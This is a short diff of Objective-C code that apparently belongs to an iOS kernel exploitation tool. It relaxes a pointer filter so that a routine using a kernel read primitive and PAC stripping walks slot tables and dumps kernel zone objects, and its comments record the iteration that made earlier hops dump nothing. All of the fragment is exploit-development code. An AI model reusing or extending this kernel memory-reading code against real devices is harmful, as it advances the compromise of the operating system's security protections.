@@ -2034,13 +2034,21 @@ typedef struct {
         if (chaseSlots) {
             NSMutableSet<NSNumber *> *hopSeen = [NSMutableSet set];
             NSUInteger hopDumped = 0;
-            // 1. slot table targets.
+            // beta92: RELAXED hop gate. beta91's hops dumped nothing --
+            // every slot target and record value is an INTERIOR pointer
+            // (mod 8 == 4 / odd offsets), and RouteBPointerPlausible's
+            // alignment gate skipped them silently. Accept any canonical
+            // kernel VA in the fd00..feff band; the 8-byte reads at obj+4
+            // stay inside a zone object except near its tail (bounded:
+            // <=72 targets).
             for (uint64_t hslot = 0; hslot < 64; hslot += 1) {
                 uint64_t raw = 0;
                 if (![self routeBReadQword:chaseSlots + hslot * 8
                                     value:&raw]) continue;
                 uint64_t t = RouteBStripPAC(raw);
-                if (!RouteBPointerPlausible(t)) continue;
+                if (!RouteBIsKernelVA(t)) continue;
+                uint64_t hband = (t >> 32) & 0xffff;
+                if (hband < 0xfd00 || hband > 0xfeff) continue;
                 NSNumber *key = @(t);
                 if ([hopSeen containsObject:key]) continue;
                 [hopSeen addObject:key];
@@ -2062,7 +2070,9 @@ typedef struct {
                 [self routeBReadQword:t + 0x10 value:&w10];
                 if (RouteBStripPAC(w0) != chaseSlots) continue;
                 uint64_t val = RouteBStripPAC(w10);
-                if (!RouteBPointerPlausible(val)) continue;
+                if (!RouteBIsKernelVA(val)) continue;
+                uint64_t vband = (val >> 32) & 0xffff;
+                if (vband < 0xfd00 || vband > 0xfeff) continue;
                 NSNumber *key = @(val);
                 if ([hopSeen containsObject:key]) continue;
                 [hopSeen addObject:key];
